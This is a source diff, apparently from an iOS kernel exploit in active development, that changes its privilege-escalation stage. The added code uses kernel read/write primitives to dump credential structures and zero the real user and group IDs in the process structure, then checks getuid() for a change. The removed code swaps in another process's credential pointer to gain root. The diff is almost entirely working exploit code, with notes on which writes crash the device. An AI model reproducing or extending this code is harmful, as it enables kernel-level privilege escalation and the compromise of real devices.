@@ -1646,108 +1646,89 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v96: B1b — systematic dump of proc and ucred at 16-aligned offsets.
-    // Goal: find a 16-aligned cold field that affects privileges.
+    // v97: B1b — (1) dump cr_rw (ucred's RW companion in writable zone),
+    //            (2) zero proc+0x30 (p_ruid/p_rgid, 16-aligned) + getuid() check.
     BOOL heapWriteOK = YES; // proven in v78/v88/v94/v95
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
-        // --- UCRED DUMP: first 0x80 bytes (16 qwords) ---
+        // --- PART 1: Dump cr_rw (ucred's read-write companion) ---
+        // XNU source: ucred+0x00 in kernel build is cr_rw pointer, not cr_link.
+        // ucred itself is ZONE_RO (3 death writes confirmed). cr_rw is in a
+        // writable zone — if it contains anything exploitable, that's the path.
+        uint64_t crRwPtr = 0;
+        krw_kreadbuf(myUcred, &crRwPtr, sizeof(crRwPtr));
         [self writeRunLog:[NSString stringWithFormat:
-            @"DUMP_SYNC UCRED_START addr=%#llx", myUcred]];
-        uint8_t ucredBuf[0x80];
-        memset(ucredBuf, 0xCC, sizeof(ucredBuf));
-        krw_kreadbuf(myUcred, ucredBuf, sizeof(ucredBuf));
-        for (int off = 0; off < 0x80; off += 8) {
-            uint64_t val;
-            memcpy(&val, ucredBuf + off, 8);
+            @"CRRW_SYNC ucred=%#llx cr_rw=%#llx", myUcred, crRwPtr]];
+
+        if ([self chainLooksLikeKernelPointer:crRwPtr]) {
+            uint8_t crRwBuf[0x80];
+            memset(crRwBuf, 0xCC, sizeof(crRwBuf));
+            krw_kreadbuf(crRwPtr, crRwBuf, sizeof(crRwBuf));
+            for (int off = 0; off < 0x80; off += 8) {
+                uint64_t val;
+                memcpy(&val, crRwBuf + off, 8);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"CRRW_SYNC cr_rw+%#x = %#llx%@",
+                    off, val, (off % 16 == 0) ? @" [16-ALIGNED]" : @""]];
+            }
+        } else {
             [self writeRunLog:[NSString stringWithFormat:
-                @"DUMP_SYNC ucred+%#x = %#llx%@",
-                off, val, (off % 16 == 0) ? @" [16-ALIGNED]" : @""]];
+                @"CRRW_SYNC SKIP cr_rw=%#llx not a kernel pointer", crRwPtr]];
         }
 
-        // --- PROC DUMP: first 0xA0 bytes (20 qwords) ---
+        // --- PART 2: Zero proc+0x30 (p_ruid/p_rgid) and check getuid() ---
+        // XNU source confirms: p_ruid(low32) | p_rgid(high32) at proc+0x30.
+        // 16-aligned, writable zone (proc+0x560 proved 3x).
+        // Kernel SHOULD read creds via ucred (proc_ro chain), not proc.
+        // If any code path reads proc p_ruid directly, getuid() might change.
+        [self writeRunLog:@"PROC30_SYNC BEGIN — cr_rw dump on disk"];
+
+        uint64_t base30 = 0xDEAD;
+        krw_kreadbuf(p + 0x30, &base30, sizeof(base30));
         [self writeRunLog:[NSString stringWithFormat:
-            @"DUMP_SYNC PROC_START addr=%#llx", p]];
-        uint8_t procBuf[0xA0];
-        memset(procBuf, 0xCC, sizeof(procBuf));
-        krw_kreadbuf(p, procBuf, sizeof(procBuf));
-        for (int off = 0; off < 0xA0; off += 8) {
-            uint64_t val;
-            memcpy(&val, procBuf + off, 8);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"DUMP_SYNC proc+%#x = %#llx%@",
-                off, val, (off % 16 == 0) ? @" [16-ALIGNED]" : @""]];
-        }
+            @"PROC30_SYNC BASE val=%#llx (p_ruid=%u p_rgid=%u)",
+            base30, (uint32_t)(base30 & 0xFFFFFFFF), (uint32_t)(base30 >> 32)]];
 
-        // --- PROC TASK AREA: 0x760-0x790 (6 qwords) ---
-        [self writeRunLog:@"DUMP_SYNC PROC_TASK_AREA"];
-        uint8_t taskBuf[0x30];
-        memset(taskBuf, 0xCC, sizeof(taskBuf));
-        krw_kreadbuf(p + 0x760, taskBuf, sizeof(taskBuf));
-        for (int off = 0; off < 0x30; off += 8) {
-            uint64_t val;
-            memcpy(&val, taskBuf + off, 8);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"DUMP_SYNC proc+%#x = %#llx%@",
-                0x760 + off, val, ((0x760 + off) % 16 == 0) ? @" [16-ALIGNED]" : @""]];
-        }
-
-        [self writeRunLog:@"DUMP_SYNC COMPLETE"];
-
-        // --- NATIVE ZERO CARRIER TEST ---
-        // v96: test the real zero64 carrier (bypasses daemon->write64Max redirect).
-        // Use proc+0x560 (16-aligned, non-zero baseline from comm field) and
-        // proc+0x558 (8 mod 16, non-zero baseline). No seeding needed — natural
-        // values serve as controls. If native zero writes 0 where baseline != 0,
-        // the carrier works. Cartography is already fsynced above via writeRunLog.
-        [self writeRunLog:@"ZERO_NATIVE_SYNC BEGIN — cartography on disk"];
-
-        // Read baselines (both non-zero in a fresh proc)
-        uint64_t base560 = 0xDEAD;
-        uint64_t base558 = 0xDEAD;
-        krw_kreadbuf(p + 0x560, &base560, sizeof(base560));
-        krw_kreadbuf(p + 0x558, &base558, sizeof(base558));
+        uint32_t preUID = (uint32_t)getuid();
+        uint32_t preEUID = (uint32_t)geteuid();
+        uint32_t preGID = (uint32_t)getgid();
+        uint32_t preEGID = (uint32_t)getegid();
         [self writeRunLog:[NSString stringWithFormat:
-            @"ZERO_NATIVE_SYNC BASE560 val=%#llx (16-aligned)", base560]];
-        [self writeRunLog:[NSString stringWithFormat:
-            @"ZERO_NATIVE_SYNC BASE558 val=%#llx (8 mod 16)", base558]];
+            @"PROC30_SYNC PRE uid=%u euid=%u gid=%u egid=%u",
+            preUID, preEUID, preGID, preEGID]];
 
-        // Activate native zero carrier
-        gForceNativeZero = YES;
+        // F2-B zero: write 0 to proc+0x30 (16-aligned)
+        [self writeRunLog:[NSString stringWithFormat:
+            @"PROC30_SYNC FIRE addr=%#llx (16-aligned)", p + 0x30]];
+        int zStatus = krw_kwrite64_f2b(p + 0x30, 0);
+        [self writeRunLog:[NSString stringWithFormat:
+            @"PROC30_SYNC WRITE status=%d", zStatus]];
 
-        // Test 1: native zero64 on proc+0x560 (16-aligned, comm field, non-zero)
+        // Readback — landed=1 unreliable (v94), only readback proves it
+        uint64_t after30 = 0xDEAD;
+        krw_kreadbuf(p + 0x30, &after30, sizeof(after30));
+        BOOL landed = (zStatus == 0 && after30 == 0 && base30 != 0);
         [self writeRunLog:[NSString stringWithFormat:
-            @"ZERO_NATIVE_SYNC FIRE560 addr=%#llx (16-aligned)", p + 0x560]];
-        int z1 = krw_kzero64(p + 0x560);
-        [self writeRunLog:[NSString stringWithFormat:@"ZERO_NATIVE_SYNC Z560 status=%d", z1]];
-        uint64_t after560 = 0xDEAD;
-        krw_kreadbuf(p + 0x560, &after560, sizeof(after560));
-        BOOL zero560ok = (z1 == 0 && after560 == 0 && base560 != 0);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"ZERO_NATIVE_SYNC V560 val=%#llx (was %#llx) landed=%d",
-            after560, base560, zero560ok ? 1 : 0]];
+            @"PROC30_SYNC READBACK val=%#llx (was %#llx) landed=%d",
+            after30, base30, landed ? 1 : 0]];
 
-        // Test 2: native zero64 on proc+0x558 (8 mod 16, non-zero baseline)
+        // Check getuid/geteuid/getgid/getegid AFTER the write
+        uint32_t postUID = (uint32_t)getuid();
+        uint32_t postEUID = (uint32_t)geteuid();
+        uint32_t postGID = (uint32_t)getgid();
+        uint32_t postEGID = (uint32_t)getegid();
+        BOOL uidChanged = (postUID != preUID || postEUID != preEUID);
         [self writeRunLog:[NSString stringWithFormat:
-            @"ZERO_NATIVE_SYNC FIRE558 addr=%#llx (8 mod 16)", p + 0x558]];
-        int z2 = krw_kzero64(p + 0x558);
-        [self writeRunLog:[NSString stringWithFormat:@"ZERO_NATIVE_SYNC Z558 status=%d", z2]];
-        uint64_t after558 = 0xDEAD;
-        krw_kreadbuf(p + 0x558, &after558, sizeof(after558));
-        BOOL zero558ok = (z2 == 0 && after558 == 0 && base558 != 0);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"ZERO_NATIVE_SYNC V558 val=%#llx (was %#llx) landed=%d",
-            after558, base558, zero558ok ? 1 : 0]];
-
-        gForceNativeZero = NO;
+            @"PROC30_SYNC POST uid=%u euid=%u gid=%u egid=%u changed=%d",
+            postUID, postEUID, postGID, postEGID, uidChanged ? 1 : 0]];
 
         [self writeRunLog:[NSString stringWithFormat:
-            @"ZERO_NATIVE_SYNC DONE z560=%d z558=%d",
-            zero560ok ? 1 : 0, zero558ok ? 1 : 0]];
+            @"PROC30_SYNC DONE landed=%d uidChanged=%d",
+            landed ? 1 : 0, uidChanged ? 1 : 0]];
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b DUMP+ZERO proc=%#llx ucred=%#llx (v96: cartography+native zero)",
+        @"B1b v97: cr_rw dump + proc+0x30 zero (p_ruid/p_rgid) proc=%#llx ucred=%#llx",
         p, myUcred]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
@@ -1784,63 +1765,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     BOOL socketActive = krw_is_socket_carrier_active();
     BOOL f2bReady = krw_is_f2b_available();
     [self writeRunLog:[NSString stringWithFormat:
-        @"B3_SYNC SKIP v95 granularity-only run (no escalation write)"]];
-    [self append:@"B3 SKIP (v95: granularity test only, no escalation)"];
+        @"B3_SYNC SKIP v97 (no escalation write — proc+0x30 test is in B1b)"]];
+    [self append:@"B3 SKIP (v97: escalation test moved to B1b proc+0x30)"];
 
-    // B3b: ucred swap — write target's ucred pointer into our proc_ro+0x30.
-    // v77: prefer F2-B (no monotonic constraint) over kmax64 (only increases).
-    if (!escalated && !socketActive &&
-        [self chainLooksLikeKernelPointer:myProcRo] &&
-        [self chainLooksLikeKernelPointer:targetProcRo]) {
-        uint64_t targetCredPtr = 0;
-        krw_kreadbuf(targetProcRo + 0x30, &targetCredPtr, sizeof(targetCredPtr));
-        uint64_t myCredPtr = 0;
-        krw_kreadbuf(myProcRo + 0x30, &myCredPtr, sizeof(myCredPtr));
-        BOOL b3bHeap = (myProcRo + 0x30) >> 32 != (scratch >> 32);
-        [self append:[NSString stringWithFormat:
-            @"B3b PLAN myProcRo=%#llx +0x30 myCred=%#llx "
-            @"targetCred=%#llx isHeap=%d heapWriteOK=%d",
-            myProcRo, myCredPtr, targetCredPtr,
-            b3bHeap ? 1 : 0, heapWriteOK ? 1 : 0]];
-        if ([self chainLooksLikeKernelPointer:targetCredPtr]) {
-            int b3bStatus;
-            if (heapWriteOK) {
-                [self append:[NSString stringWithFormat:
-                    @"B3b F2B ATTEMPT addr=%#llx val=%#llx",
-                    myProcRo + 0x30, targetCredPtr]];
-                b3bStatus = krw_kwrite64_f2b(myProcRo + 0x30, targetCredPtr);
-            } else if (targetCredPtr > myCredPtr) {
-                [self append:[NSString stringWithFormat:
-                    @"B3b KMAX64 ATTEMPT addr=%#llx val=%#llx",
-                    myProcRo + 0x30, targetCredPtr]];
-                b3bStatus = krw_kmax64(myProcRo + 0x30, targetCredPtr);
-            } else {
-                [self append:@"B3b SKIP no F2-B and targetCred <= ourCred"];
-                goto b3b_done;
-            }
-            [self append:[NSString stringWithFormat:
-                @"B3b status=%d error=%@", b3bStatus,
-                b3bStatus == KRWStatusOK ? @"none" : krw_last_error()]];
-            if (b3bStatus == KRWStatusOK) {
-                usleep(200 * 1000);
-                uint32_t newUID = (uint32_t)getuid();
-                uint32_t newEUID = (uint32_t)geteuid();
-                escalated = (newUID == 0);
-                [self append:[NSString stringWithFormat:
-                    @"B3b RESULT uid=%u euid=%u ROOT=%d",
-                    newUID, newEUID, escalated ? 1 : 0]];
-            }
-        } else {
-            [self append:@"B3b SKIP targetCred not a valid kernel pointer"];
-        }
-    } else if (escalated) {
-        [self append:@"B3b SKIP already escalated via B3"];
-    } else {
-        [self append:[NSString stringWithFormat:
-            @"B3b SKIP socketActive=%d myProcRo=%#llx targetProcRo=%#llx",
-            socketActive ? 1 : 0, myProcRo, targetProcRo]];
-    }
-    b3b_done:
+    // v97: B3b SKIPPED — proc_ro is ZONE_RO (confirmed: v96 B3b killed device,
+    // plus XNU source shows proc_ro is in a read-only zone like ucred).
+    [self writeRunLog:@"B3b_SYNC SKIP v97 — proc_ro is ZONE_RO (v96 death + XNU source)"];
+    [self append:@"B3b SKIP (v97: proc_ro ZONE_RO confirmed by v96 death)"];
 
     [self append:[NSString stringWithFormat:
         @"=== PHASE B COMPLETE === escalated=%d", escalated ? 1 : 0]];
